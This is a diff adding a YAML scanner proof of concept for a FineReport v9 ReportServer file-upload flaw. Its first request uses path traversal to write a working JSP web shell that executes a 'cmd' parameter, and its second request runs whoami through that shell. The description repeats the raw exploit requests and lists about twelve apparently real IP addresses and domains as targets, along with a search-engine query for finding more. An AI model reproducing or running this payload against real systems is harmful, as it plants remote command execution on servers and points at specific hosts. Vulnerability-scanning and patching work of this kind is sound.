@@ -1,0 +1,91 @@
+Id:
+VulnIde: 'vuln-Tss-0348-3'
+Name: '帆软 v9 ReportServer 报表软件 ReportServer文件 filePath 参数文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/WebReport/ReportServer'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"__CONTENT__":"<%java.io.InputStream in = Runtime.getRuntime().exec(request.getParameter(\"cmd\")).getInputStream();int a = -1;byte[] b = new byte[2048];while((a=in.read(b))!=-1){out.println(new String(b));}%>","cmd":"design_save_svg","op":"svginit","filePath":"httpchartmapsvg/../../../log.svgCBed467BfbeB1caF.jsp"}
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: GET
+    Url: '/WebReport/log.svgCBed467BfbeB1caF.jsp?cmd=whoami'
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】fofa
+
+
+  app="帆软-FineReport"
+
+  exp
+
+
+  POST /WebReport/ReportServer HTTP/1.1
+  Host: 119.84.139.156:81
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/json
+  Accept-Encoding: gzip
+  Content-Length: 317
+
+  {"__CONTENT__":"
+  ","cmd":"design_save_svg","op":"svginit","filePath":"httpchartmapsvg/../../../log.svgCBed467BfbeB1caF.jsp"}
+
+
+  GET /WebReport/log.svgCBed467BfbeB1caF.jsp?cmd=whoami HTTP/1.1
+  Host: 119.84.139.156:81
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Accept-Encoding: gzip
+
+
+  report.elementwin.com:80
+  https://report.elementwin.com
+  117.27.235.72:9009
+  118.190.78.32:8080
+  119.84.139.156:81
+  https://122.114.167.82
+  122.114.167.82:80
+  122.224.56.147:8081
+  122.224.56.147:80
+  https://122.224.56.147
+  221.12.118.171:8081
+  hy.lngkic.com:80
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `log.svgcbed467bfbeb1caf.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-4509）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://122.114.167.82'
+PocType: yaml
+PocNum: 2
+Hash: ""
